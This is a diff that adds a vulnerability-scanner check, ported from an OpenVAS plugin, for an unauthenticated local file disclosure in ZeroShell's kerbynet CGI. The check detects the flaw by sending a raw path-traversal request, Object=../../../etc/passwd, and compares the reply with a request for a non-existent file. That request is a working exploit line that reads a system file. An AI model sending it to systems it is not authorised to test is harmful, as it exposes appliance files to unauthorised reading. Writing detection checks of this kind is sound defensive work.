@@ -1,0 +1,108 @@
+# ZeroShell 2.0RC2 — local file disclosure through /cgi-bin/kerbynet (Section=NoAuthREQ&Action=Render)
+#
+# The NoAuthREQ section of kerbynet renders the file named by the Object parameter without sanitising it, so
+# ../ sequences read any file of the appliance without authentication.
+#
+# Detection (QoD 75, read-only):
+#   1. The start page must be ZeroShell (<title>ZeroShell or a /cgi-bin/kerbynet link).
+#   2. GET /cgi-bin/kerbynet?Section=NoAuthREQ&Action=Render&Object=../../../etc/passwd must return a passwd line;
+#      the same request for a random non-existent file must not. The request goes over a plain socket so the
+#      ../ sequences reach the server unchanged.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_zeroshell_lfi_08_13.nasl (GPL-2.0-only).
+# Improvement over the NASL: non-existent-file control, so a server that returns the same text for every Object is discarded.
+uid: 8bc14b84-90a4-43a1-904d-81ac26899a8e
+name: "ZeroShell kerbynet Render local file disclosure"
+description: |
+  The kerbynet CGI of ZeroShell renders the file named by the Object parameter of its NoAuthREQ section without
+  sanitising it, so an unauthenticated client can read any file of the appliance with ../ sequences.
+
+  This check requires the ZeroShell start page, then requests the Render action with a traversal to
+  /etc/passwd sent over a raw socket. The issue is reported when the reply holds a passwd line and the same
+  request for a random non-existent file returns none. Nothing is written to the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [zeroshell, kerbynet, file-read, path-traversal, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2013/gb_zeroshell_lfi_08_13.nasl (GPL-2.0-only)
+  - "https://zeroshell.org/"
+
+steps:
+  - id: init-fp
+    action: set_var
+    var_name: fp
+    var_value: {status: 0, body: ""}
+
+  - id: init-passwd
+    action: set_var
+    var_name: passwd
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: fingerprint
+    action: http_request
+    method: GET
+    path: "/"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: fp
+
+  - id: gate
+    action: script
+    store_as: g
+    code: |
+      #{ ok: fp.status > 0 && type_of(fp.body) == "string" && (stridx(fp.body, "<title>ZeroShell") >= 0 || stridx(fp.body, "/cgi-bin/kerbynet") >= 0) }
+
+  - id: ctl-name
+    action: script
+    store_as: ctl_name
+    code: '"noctis" + rand_hex(6)'
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /cgi-bin/kerbynet?Section=NoAuthREQ&Action=Render&Object=../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    condition: "g.ok"
+    store_as: passwd
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /cgi-bin/kerbynet?Section=NoAuthREQ&Action=Render&Object=../../../etc/{{ctl_name}} HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    condition: "g.ok"
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let txt = |r| if r.connected && type_of(r.banner) == "string" { r.banner } else { "" };
+      let hit = |b| ereg("root:.*:0:0", b);
+      #{ ok: g.ok && passwd.connected && ctl.connected && hit.call(txt.call(passwd)) && !hit.call(txt.call(ctl)) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "ZeroShell kerbynet Render local file disclosure"
+        description: "A request for the NoAuthREQ Render action of /cgi-bin/kerbynet with ../ sequences returned a passwd line on a ZeroShell appliance, while a request for a non-existent file returned nothing of the kind: any file of the appliance can be read without authentication."
+        remediation: "Upgrade ZeroShell to a release that fixes the Render action, and do not expose its web interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /cgi-bin/kerbynet?Section=NoAuthREQ&Action=Render&Object=../../../etc/passwd returned a passwd line; a random non-existent file did not"
+      stop: true
